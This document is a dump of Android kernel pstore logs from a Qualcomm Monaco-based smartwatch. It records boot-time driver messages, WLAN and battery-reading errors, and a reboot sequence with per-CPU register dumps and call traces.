+[-] PS| [   35.367967][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 540 (/system/bin/servicemanager)
+[-] PS| [   35.463153][  T278] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   35.463502][  T278] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   35.463513][  T278] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   35.818379][  T278] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   35.818729][  T278] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| [   35.818741][  T278] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| [   35.940471][  T918] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   35.951875][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 540 (/system/bin/servicemanager)
+[-] PS| [   36.367991][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 540 (/system/bin/servicemanager)
+[-] PS| [   36.481591][  T278] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| [   36.541513][  T918] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   36.953440][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 540 (/system/bin/servicemanager)
+[-] PS| [   37.142432][  T918] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   37.368710][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 540 (/system/bin/servicemanager)
+[-] PS| [   37.638277][   T68] icnss2_qmi: Invalid Hang Data details, Offset:0x0, Length:0x0
+[-] PS| [   37.743286][  T918] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| [   39.468295][ T1405] wlan_pld:pld_get_user_msi_assignment:2241:: Not supported on type 1
+[-] PS| [   39.468373][ T1405] [kworke][0x3594cf324d43][00:53:58.838336] qca_cld3_wlan: [1405:E:TXRX] hif_print_hal_shadow_register_cfg: CONFIG_SHADOW_V2 not defined
+[-] PS| [   39.729641][ T1405] [kworke][0x3594cf7ed84d][00:53:59.099603] qca_cld3_wlan: [1405:E:QDF] __cds_get_context: Module ID 66 context is Null (via hdd_update_ol_config)
+[-] PS| [   39.734927][ T1405] [kworke][0x3594cf8064b9][00:53:59.104889] qca_cld3_wlan: [1405:E:QDF] __cds_get_context: Module ID 66 context is Null (via cds_open)
+[-] PS| [   39.752274][ T1405] [kworke][0x3594cf85797d][00:53:59.122233] qca_cld3_wlan: [1405:F:WMA] WMA --> wmi_unified_attach - success
+[-] PS| [   39.763910][ T1405] [kworke][0x3594cf88e243][00:53:59.133869] qca_cld3_wlan: [1405:E:QDF] htc_wait_target: Target Ready! TX resource : 2 size:2184, MaxMsgsPerHTCBundle = 1
+[-] PS| [   39.763944][ T1405] [kworke][0x3594cf88e528][00:53:59.133908] qca_cld3_wlan: [1405:E:QDF] htc_setup_target_buffer_assignments: SVS Index : 1 TX : 0x100 : alloc:2
+[-] PS| [   39.774505][   T66] [kworke][0x3594cf8bfd16][00:53:59.144467] qca_cld3_wlan: [66:E:QDF] Cannot malloc 0 bytes @ policy_mgr_init_dbs_hw_mode:1566
+[-] PS| [   39.774936][   T66] [kworke][0x3594cf8c1d8b][00:53:59.144899] qca_cld3_wlan: [66:E:WMA] wma_update_supported_bands: wrong supported band
+[-] PS| [   39.775052][   T66] [kworke][0x3594cf8c2638][00:53:59.145015] qca_cld3_wlan: [66:E:TIF] get_sar_flag: failed to parse sar falg
+[-] PS| [   39.775074][   T66] [kworke][0x3594cf8c27e1][00:53:59.145037] qca_cld3_wlan: [66:E:TIF] init_deinit_populate_twt_cap_ext2: Extraction of twt capability failed
+[-] PS| [   39.775092][   T66] [kworke][0x3594cf8c2941][00:53:59.145056] qca_cld3_wlan: [66:E:TIF] init_deinit_populate_dbs_or_sbs_cap_ext2: Extraction of twt capability failed
+[-] PS| [   39.775147][   T66] [kworke][0x3594cf8c2d62][00:53:59.145111] qca_cld3_wlan: [66:E:QDF] copy_fw_abi_version_tlv: copy_fw_abi_version_tlv: INIT_CMD version: 1, 0, 0x5f414351, 0x4c4d, 0x0, 0x0
+[-] PS| [   39.791288][   T66] [kworke][0x3594cf90e7cd][00:53:59.161250] qca_cld3_wlan: [66:E:QDF] ready_extract_init_status_tlv: ready_extract_init_status_tlv:0
+[-] PS| [   39.792333][   T66] [kworke][0x3594cf91364e][00:53:59.162296] qca_cld3_wlan: [66:E:HDD] __wlan_hdd_validate_mac_address: MAC is all zero (via hdd_update_tgt_cfg)
+[-] PS| [   39.810570][ T1405] [kworke][0x3594cf968dff][00:53:59.180532] qca_cld3_wlan: [1405:E:WMI] send_action_oui_cmd_tlv: Invalid action id
+[-] PS| [   39.810811][ T1405] [kworke][0x3594cf96a012][00:53:59.180773] qca_cld3_wlan: [1405:E:QDF] Cannot malloc 0 bytes @ hdd_init_channel_avoidance:12616
+[-] PS| [   43.701101][   T82] rpmsg_trysend failed: -16
+[-] PS| [   43.916280][ T2170] bt_gpio_sw_ctrl not configured
+[-] PS| [   49.891418][ T1342] [kworke][0x3594db1fed8b][00:54:09.261379] qca_cld3_wlan: [1342:E:WMI] wmi_unified_unregister_event_handler: event handler is not registered: evt id 0x1d01a
+[-] PS| [   49.892913][ T1731] [schedu][0x3594db205d9a][00:54:09.262874] qca_cld3_wlan: [1731:E:SYS] Processing SYS MC STOP
+[-] PS| [   73.738230][  T469] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=255 now=1
+[-] PS| [   73.743830][  T469] bt541_ts_device 1-0020: bt541_ts_suspend start!
+[-] PS| [   73.798237][  T469] bt541_ts_device 1-0020: bt541_ts_suspend end 
+[-] PS| [   73.940653][  T469] bt541_ts_device[zinitix_panel_notifier_cb: 4103] [touch]zinitix_panel_notifier_cb(suspend) notif_type=1,last=1 now=1
+[-] PS| [   73.940697][  T469] bt541_ts_device[zinitix_panel_notifier_cb: 4118] do not do bt541_ts_suspend
+[-] PS| [   74.753653][ T2969] st21nfc_dev_write : i2c_master_send returned -107
+[-] PS| [  102.066280][    T0] msm_rpm_flush_requests: Error: more than 24 requests are buffered
+[-] PS| [  182.208422][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  182.261963][ T1031] [vndbin][0x3595729c5a44][00:56:21.631896] qca_cld3_wlan: [1031:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  182.262052][ T1031] [vndbin][0x3595729c632c][00:56:21.632014] qca_cld3_wlan: [1031:E:QDF] __cds_get_context: Module ID 61 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  182.262066][ T1031] [vndbin][0x3595729c6445][00:56:21.632029] qca_cld3_wlan: [1031:E:QDF] __cds_get_context: Module ID 71 context is Null (via hdd_pld_request_bus_bandwidth)
+[-] PS| [  182.303908][ T1031] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr before_shutdown event. response result: 1
+[-] PS| [  182.303964][ T1031] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  182.321667][  T469] bt541_ts_device[zinitix_panel_notifier_cb: 4122] [touch]zinitix_panel_notifier_cb(DRM_PANEL_EVENT_FPS_CHANGE)+
+[-] PS| [  182.322112][  T469] tag mismatch entry->tag:1 tag:2
+[-] PS| [  182.857321][ T1342] [kworke][0x3595734ac7dc][00:56:22.227278] qca_cld3_wlan: [1342:E:QDF] __cds_get_context: Module ID 61 context is Null (via wlan_hdd_pld_uevent)
+[-] PS| [  182.874893][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  182.914493][ T1031] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr after_shutdown event. response result: 1
+[-] PS| [  182.914532][ T1031] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| [  182.946849][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.012418][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.012568][  T316] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.014200][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.017618][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.018189][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.018658][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.018961][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.019244][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.019370][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.019462][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.019540][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  183.019691][  T308] QSEECOM: qseecom_vaddr_unmap: Trying to unmap vaddr
+[-] PS| [  184.437489][ T1318] dwc3 4e00000.dwc3: request 0000000000000000 was not queued to ep0out
+[-] PS| [  190.143206][    T1] sysrq: Kill All Tasks
+[-] PS| [  190.145457][    T1] init: sync() after umount...
+[-] PS| [  190.145801][    T1] init: sync() after umount took0ms
+[-] PS| [  190.146050][  T147] printk: ueventd: 240 output lines suppressed due to ratelimiting
+[-] PS| [  190.155539][ T1032] printk: rmt_storage: 4 output lines suppressed due to ratelimiting
+[-] PS| [  190.156815][  T586] adsprpc: fastrpc_pm_relax: ch type 1, tgid 586
+[-] PS| [  190.248358][    T1] QDL: qcom_dload_reboot:  cmd shell, 0
+[-] PS| [  190.248422][    T1] QDL: set_download_mode: mode = 0
+[-] PS| [  190.253545][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown++
+[-] PS| [  190.253742][    T1] bt541_ts_device[zinitix_shutdown_power_control: 1312] zinitix_shutdown_power down success
+[-] PS| [  190.253773][    T1] bt541_ts_device 1-0020: bt541_ts_shutdown--
+[-] PS| [  190.254299][    T1] arm-smmu 59a0000.kgsl-smmu: disabling translation
+[-] PS| [  190.291919][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_driver_shutdown called 1
+[-] PS| [  190.305878][    T1] msm_geni_serial 4a94000.qcom,qup_uart: msm_geni_serial_remove driver removed 1
+[-] PS| [  190.306058][    T1] arm-smmu c600000.apps-smmu: disabling translation
+[-] PS| [  190.311272][    T1] reboot: Restarting system with command 'shell'
+[-] PS| [  190.311371][    C1] VendorHooks: CPU1: stopping
+[-] PS| [  190.311404][    C1] CPU: 1 PID: 0 Comm: swapper/1 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  190.311436][    C1] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  190.311458][    C1] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  190.311488][    C1] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  190.311528][    C1] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  190.311556][    C1] sp : ffffffc0080f3d40
+[-] PS| [  190.311576][    C1] x29: ffffffc0080f3d80 x28: 000000000682aaab x27: 000000000025a91d
+[-] PS| [  190.311625][    C1] x26: 00003594a208069c x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  190.311663][    C1] x23: 0000000000000001 x22: 000035957bd294f3 x21: ffffff801a25c940
+[-] PS| [  190.311702][    C1] x20: ffffff806f2a4240 x19: ffffff80031c6c00 x18: ffffffc0080f5020
+[-] PS| [  190.311741][    C1] x17: ffffff806f2983e8 x16: 0000002cb4919200 x15: 0000002cb4919200
+[-] PS| [  190.311779][    C1] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  190.311817][    C1] x11: 0000000000000000 x10: 000000000001e7d0 x9 : ffffffd03a659500
+[-] PS| [  190.311855][    C1] x8 : 00000000000000e0 x7 : 0000002c4d27d817 x6 : ffffffd035e05000
+[-] PS| [  190.311892][    C1] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 000000000001cbe7
+[-] PS| [  190.311929][    C1] x2 : ffffff806f2a4240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  190.311968][    C1] Call trace:
+[-] PS| [  190.311990][    C1]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  190.312019][    C1]  do_idle+0x300/0x598
+[-] PS| [  190.312047][    C1]  cpu_startup_entry+0x84/0x90
+[-] PS| [  190.312075][    C1]  secondary_start_kernel+0x294/0x314
+[-] PS| [  190.312106][    C1]  __secondary_switched+0x9c/0xa0
+[-] PS| [  190.312142][    C3] VendorHooks: CPU3: stopping
+[-] PS| [  190.312170][    C3] CPU: 3 PID: 0 Comm: swapper/3 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  190.312200][    C3] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  190.312221][    C3] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  190.312251][    C3] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  190.312282][    C3] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  190.312309][    C3] sp : ffffffc008213d40
+[-] PS| [  190.312328][    C3] x29: ffffffc008213d80 x28: 000000000682aaab x27: 000000000025a91d
+[-] PS| [  190.312369][    C3] x26: 00003594a208069c x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  190.312409][    C3] x23: 0000000000000003 x22: 000035957bd29506 x21: ffffff801a25c940
+[-] PS| [  190.312446][    C3] x20: ffffff806f2de240 x19: ffffff80031c4800 x18: ffffffc0080f9020
+[-] PS| [  190.312485][    C3] x17: ffffff806f2d23e8 x16: 0000002cb4ce9b00 x15: 0000002cb4ce9b00
+[-] PS| [  190.312522][    C3] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  190.312560][    C3] x11: 0000000000000000 x10: 000000000001df4c x9 : ffffffd03a659500
+[-] PS| [  190.312598][    C3] x8 : 00000000000000e0 x7 : 0000002c4c33b417 x6 : ffffffd035e05000
+[-] PS| [  190.312637][    C3] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 0000000000028f43
+[-] PS| [  190.312674][    C3] x2 : ffffff806f2de240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  190.312713][    C3] Call trace:
+[-] PS| [  190.312731][    C3]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  190.312760][    C3]  do_idle+0x300/0x598
+[-] PS| [  190.312785][    C3]  cpu_startup_entry+0x84/0x90
+[-] PS| [  190.312811][    C3]  secondary_start_kernel+0x294/0x314
+[-] PS| [  190.312839][    C3]  __secondary_switched+0x9c/0xa0
+[-] PS| [  190.312869][    C2] VendorHooks: CPU2: stopping
+[-] PS| [  190.312898][    C2] CPU: 2 PID: 0 Comm: swapper/2 Tainted: G           OE     5.15.144-android13-8-gc8ae98590581-ab151 #1
+[-] PS| [  190.312929][    C2] Hardware name: Qualcomm Technologies, Inc. Monaco IDP V1.0 (DT)
+[-] PS| [  190.312949][    C2] pstate: 20400005 (nzCv daif +PAN -UAO -TCO -DIT -SSBS BTYPE=--)
+[-] PS| [  190.312978][    C2] pc : cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  190.313008][    C2] lr : cpuidle_enter_state+0x790/0x87c
+[-] PS| [  190.313035][    C2] sp : ffffffc00820bd40
+[-] PS| [  190.313054][    C2] x29: ffffffc00820bd80 x28: 000000000682aaab x27: 000000000025a91d
+[-] PS| [  190.313095][    C2] x26: 00003594a208069c x25: 0000000000000015 x24: 00ffffffffffffff
+[-] PS| [  190.313134][    C2] x23: 0000000000000002 x22: 000035957bd294fe x21: ffffff801a25c940
+[-] PS| [  190.313173][    C2] x20: ffffff806f2c1240 x19: ffffff80031c1200 x18: ffffffc0080f7020
+[-] PS| [  190.313211][    C2] x17: ffffff806f2b53e8 x16: 0000002cb4ce9b00 x15: 0000002cb4ce9b00
+[-] PS| [  190.313249][    C2] x14: 0000000000000017 x13: 0000000000000000 x12: 0000000000000017
+[-] PS| [  190.313286][    C2] x11: 0000000000000000 x10: 000000000001ce28 x9 : ffffffd03a659500
+[-] PS| [  190.313324][    C2] x8 : 00000000000000e0 x7 : 0000002c44929417 x6 : ffffffd035e05000
+[-] PS| [  190.313361][    C2] x5 : 0000000000000001 x4 : 0000000000000001 x3 : 0000000000029137
+[-] PS| [  190.313398][    C2] x2 : ffffff806f2c1240 x1 : 0000000000000000 x0 : 0000000000000000
+[-] PS| [  190.313437][    C2] Call trace:
+[-] PS| [  190.313456][    C2]  cpuidle_enter_state+0x3b4/0x87c
+[-] PS| [  190.313484][    C2]  do_idle+0x300/0x598
+[-] PS| [  190.313510][    C2]  cpu_startup_entry+0x84/0x90
+[-] PS| [  190.313535][    C2]  secondary_start_kernel+0x294/0x314
+[-] PS| [  190.313563][    C2]  __secondary_switched+0x9c/0xa0
+[-] pstore: /sys/fs/pstore/console-ramoops-0 tail done (400 of 623 lines)
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 -> 65535 bytes, dumping tail
+[-] PS| <3>[    7.343749][   T66] [drm:_sde_vbif_populate_qos_parsing:3651] [sde error]invalid qos table for client:0, prop:9
+[-] PS| <6>[    7.343803][   T66] [drm:_sde_kms_hw_init_blocks:4922] sde hardware revision:0x60080000
+[-] PS| <6>[    7.344614][   T66] [drm:dsi_panel_get_mode [msm_drm]] [msm-dsi-info]: default topology: lm: 1 comp_enc:0 intf: 1
+[-] PS| <6>[    7.381672][  T377] msm_sharedmem: msm_sharedmem_probe: Device created for client 'rmtfs'
+[-] PS| <6>[    7.435255][  T379] msm_vidc_v4l2 5a00000.qcom,vidc:non_secure_cb: Adding to iommu group 15
+[-] PS| <6>[    7.457802][   T66] [drm] cont_splash enabled in 1 of 1 display(s)
+[-] PS| <6>[    7.457966][   T66] [drm:dsi_ctrl_isr_configure [msm_drm]] [msm-dsi-info]: dsi-ctrl-0: IRQ 174 registered
+[-] PS| <6>[    7.460374][   T66] [drm] Initialized msm_drm 1.4.0 20130625 for 5e00000.qcom,mdss_mdp on minor 0
+[-] PS| <5>[    7.460531][   T54] audit: type=1400 audit(3068043.763:5): avc:  denied  { sys_admin } for  pid=66 comm="kworker/u8:2" capability=21  scontext=u:r:kernel:s0 tcontext=u:r:kernel:s0 tclass=capability permissive=0
+[-] PS| <6>[    7.477835][   T66] slatecom_dev:slate_daemon_probe success
+[-] PS| <6>[    7.477892][   T66] slatecom_dev:subsys registration for id = 0, ssr domain = slatefw
+[-] PS| <6>[    7.477902][   T66] slatecom_dev:subsys registration for id = 1, ssr domain = mpss
+[-] PS| <6>[    7.477908][   T66] slatecom_dev:subsys registration for id = 2, ssr domain = lpass
+[-] PS| <6>[    7.482406][  T379] msm_vidc_v4l2 5a00000.qcom,vidc:secure_bitstream_cb: Adding to iommu group 16
+[-] PS| <6>[    7.490400][  T379] msm_vidc_v4l2 5a00000.qcom,vidc:secure_pixel_cb: Adding to iommu group 17
+[-] PS| <6>[    7.498501][  T379] msm_vidc_v4l2 5a00000.qcom,vidc:secure_non_pixel_cb: Adding to iommu group 18
+[-] PS| <6>[    7.509616][  T379] disp_cc-monaco 5f00000.clock-controller: sync-state
+[-] PS| <14>[    7.537876][    T1] init: Command 'copy /dev/cpuset/cpus /dev/cpuset/system-background/cpus' action=init (/system/etc/init/hw/init.rc:371) took 129ms and succeeded
+[-] PS| <14>[    7.661807][    T1] init: Command 'copy /dev/cpuset/cpus /dev/cpuset/restricted/cpus' action=init (/system/etc/init/hw/init.rc:377) took 121ms and succeeded
+[-] PS| <6>[    7.680474][  T364] RNDIS_IPA module is loaded.
+[-] PS| <14>[    7.769701][    T1] init: Command 'copy /dev/cpuset/cpus /dev/cpuset/top-app/cpus' action=init (/system/etc/init/hw/init.rc:381) took 105ms and succeeded
+[-] PS| <3>[    7.813574][  T428] OTG irq (-22) / gpio (-22) not defined
+[-] PS| <3>[    7.814373][  T428] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: cp_parallel_mode channel unavailable, -19
+[-] PS| <3>[    7.814406][  T428] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <6>[    7.816358][  T418] cpuidle: using governor qcom-cpu-lpm
+[-] PS| <14>[    7.861561][    T1] init: Command 'copy /dev/cpuset/cpus /dev/cpuset/camera-daemon/cpus' action=init (/system/etc/init/hw/init.rc:386) took 89ms and succeeded
+[-] PS| <6>[    7.865406][  T428] of_batterydata_get_best_profile: 5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022 found
+[-] PS| <6>[    7.865454][  T428] REMOTE-FG: remote_bms_init: smblite remote-fg registered - battery detected:5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022
+[-] PS| <3>[    7.865603][  T428] mobvoi disable hvdcp detect
+[-] PS| <3>[    7.878940][   T95] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: resistance_id channel unavailable, -19
+[-] PS| <3>[    7.878969][   T95] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <3>[    7.879220][   T95] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[    7.879231][   T95] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <6>[    7.879438][   T95] of_batterydata_get_best_profile: 5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022 found
+[-] PS| <3>[    7.879489][   T95] PM5100_charger: jeita_update_work: Couldn't get Soft Jeita hysteresis thresholds rc=-22
+[-] PS| <3>[    7.884944][   T95] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <6>[    7.922214][  T450] entry slate_fstream_bridge_init
+[-] PS| <6>[    7.994244][  T364] IPA clients manager init
+[-] PS| <6>[    7.994268][  T364] ipa_usb driver init
+[-] PS| <6>[    8.025328][  T364] ipa_usb registered successfully
+[-] PS| <6>[    8.025349][  T364] exit: IPA_USB init success!
+[-] PS| <6>[    8.025355][  T364] ipa_wdi3 registered successfully
+[-] PS| <6>[    8.025360][  T364] ipa_gsb registered successfully
+[-] PS| <6>[    8.025364][  T364] ipa_uc_offload registered successfully
+[-] PS| <6>[    8.025369][  T364] ipa_mhi registered successfully
+[-] PS| <6>[    8.025373][  T364] ipa_wigig registered successfully
+[-] PS| <6>[    8.025377][  T364] ipa_eth registered successfully
+[-] PS| <6>[    8.025383][  T364] ipa_qdss registered successfully
+[-] PS| <14>[    8.129880][    T1] init: Command 'mount pstore pstore /sys/fs/pstore nodev noexec nosuid' action=init (/system/etc/init/hw/init.rc:451) took 138ms and succeeded
+[-] PS| <6>[    8.189969][  T438] DATARMNET7eb0fa5c8f(): rmnet_wlan initializing
+[-] PS| <6>[    8.190028][  T438] DATARMNET7eb0fa5c8f(): rmnet_wlan_set_hooks set
+[-] PS| <6>[    8.234165][  T428] SMBLITE: Mode=SMBC Conn=uUSB USB Present=1 Battery present=1 health=1 charge=1
+[-] PS| <6>[    8.234371][  T428] PM5100_charger charger probed successfully, charger_present=1
+[-] PS| <14>[    8.234758][    T1] init: Command 'write /dev/cpu_variant:${ro.bionic.2nd_arch} ${ro.bionic.2nd_cpu_variant}' action=init (/system/etc/init/hw/init.rc:477) took 0ms and failed: property 'ro.bionic.2nd_arch' doesn't exist while expanding '/dev/cpu_variant:${ro.bionic.2nd_arch}'
+[-] PS| <14>[    8.234990][    T1] init: Command 'chmod 0444 /dev/cpu_variant:${ro.bionic.2nd_arch}' action=init (/system/etc/init/hw/init.rc:478) took 0ms and failed: property 'ro.bionic.2nd_arch' doesn't exist while expanding '/dev/cpu_variant:${ro.bionic.2nd_arch}'
+[-] PS| <3>[    8.237620][    T6] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <6>[    8.252335][  T485] Loading st21nfc driver
+[-] PS| <6>[    8.273483][  T374] kgsl-iommu 59a0000.qcom,kgsl-iommu:gfx3d_user: Adding to iommu group 19
+[-] PS| <6>[    8.274456][  T374] kgsl-iommu 59a0000.qcom,kgsl-iommu:gfx3d_secure: Adding to iommu group 20
+[-] PS| <14>[    8.281477][    T1] init: starting service 'logd'...
+[-] PS| <14>[    8.282119][    T1] init: Created socket '/dev/socket/logd', mode 666, user 1036, group 1036
+[-] PS| <14>[    8.282639][    T1] init: Created socket '/dev/socket/logdr', mode 666, user 1036, group 1036
+[-] PS| <6>[    8.314800][   T10] irq: IRQ204: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <6>[    8.314827][   T10] st21nfc probe start
+[-] PS| <7>[    8.314835][   T10] Unable to add GPIO mapping table
+[-] PS| <7>[    8.314987][   T10] [dsc]st21nfc_probe:[OPTIONAL] clk_pinctrl set
+[-] PS| <7>[    8.315004][   T10] st21nfc_probe : debug irq_gpio = 407, client-irq =  204
+[-] PS| <6>[    8.315210][   T10] st21nfc probe end
+[-] PS| <6>[    8.325952][  T478] slatecom: slate_spi_probe: slate_spi_probe started
+[-] PS| <6>[    8.334203][  T478] irq: IRQ205: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <6>[    8.334233][  T478] slatecom: slate_spi_probe: slate_spi_probe success
+[-] PS| <6>[    8.334239][  T478] slatecom: slate_spi_probe: Slatecom Probed successfully
+[-] PS| <6>[    8.334378][  T478] spi_geni 4a90000.spi: spi_geni_probe: completed 0
+[-] PS| <4>[    8.340513][   T66] tz_log_dlkm:[tzdbg_get_tz_version][1733]: tz diag version is 2401000
+[-] PS| <3>[    8.340569][   T66] tz_log c125720.tz-log: RM log address is not defined
+[-] PS| <6>[    8.340696][   T66] tz_log_dlkm:[tzdbg_query_encrypted_log][1762]: SCM_CALL : SYS CALL NOT SUPPORTED IN TZ
+[-] PS| <3>[    8.340724][   T66] tz_log_dlkm:[tzdbg_init_tme_log][1421]: Tme Crashdump address offset need to be defined!
+[-] PS| <4>[    8.340737][   T66] tz_log_dlkm:[tz_log_probe][1889]: Tme log initialization failed!
+[-] PS| <6>[    8.347610][  T374] kgsl-3d 5900000.qcom,kgsl-3d0: bound 59a0000.qcom,kgsl-iommu (ops kgsl_mmu_component_ops [msm_kgsl])
+[-] PS| <6>[    8.350887][  T374] kgsl-3d 5900000.qcom,kgsl-3d0: bound 59a0000.qcom,kgsl-iommu:gfx3d_user (ops kgsl_mmu_cb_component_ops [msm_kgsl])
+[-] PS| <6>[    8.353632][  T374] kgsl-3d 5900000.qcom,kgsl-3d0: bound 59a0000.qcom,kgsl-iommu:gfx3d_secure (ops kgsl_mmu_cb_component_ops [msm_kgsl])
+[-] PS| <3>[    8.366812][   T65] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <4>[    8.366842][   T65] thermal thermal_zone6: failed to read out thermal zone (-61)
+[-] PS| <3>[    8.368593][  T133] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <4>[    8.368637][  T133] thermal thermal_zone6: failed to read out thermal zone (-61)
+[-] PS| <6>[    8.404691][  T500] zram: Added device: zram0
+[-] PS| <3>[    8.405647][  T529] smcinvoke: smcinvoke_start_adci_thread: ADCI feature is not supported on this chipsets, ret = 2
+[-] PS| <6>[    8.405677][  T529] tzobject_delete: me->fd = 0, me->refs = 0, files = 00000000c2165925
+[-] PS| <4>[    8.405690][  T529] smcinvoke: smcinvoke_postprocess_kthread_func: kthread(worker_thread) processed, worker_thread type is 2 
+[-] PS| <3>[    8.425471][  T374] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <4>[    8.425501][  T374] thermal thermal_zone6: failed to read out thermal zone (-61)
+[-] PS| <6>[    8.433626][  T374] gpu_cc-monaco 5990000.clock-controller: sync-state
+[-] PS| <3>[    8.446849][  T206] msm-dwc3 4e00000.hsusb: IRQ dp_hs_phy_irq not found
+[-] PS| <3>[    8.446891][  T206] msm-dwc3 4e00000.hsusb: IRQ dm_hs_phy_irq not found
+[-] PS| <3>[    8.446901][  T206] msm-dwc3 4e00000.hsusb: IRQ ss_phy_irq not found
+[-] PS| <3>[    8.446964][  T206] msm-dwc3 4e00000.hsusb: Nominal values not found.
+[-] PS| <3>[    8.446975][  T206] msm-dwc3 4e00000.hsusb: Using default bus votes
+[-] PS| <3>[    8.447796][  T206] msm-dwc3 4e00000.hsusb: Unable to get vbus regulator err: -19
+[-] PS| <4>[    8.452890][  T263] qca_cld3_wlan: no symbol version for register_cld_cmd_cb
+[-] PS| <3>[    8.466686][  T206] Monaco ICC Sync State done
+[-] PS| <6>[    8.466720][  T206] gcc-monaco 1400000.clock-controller: sync-state
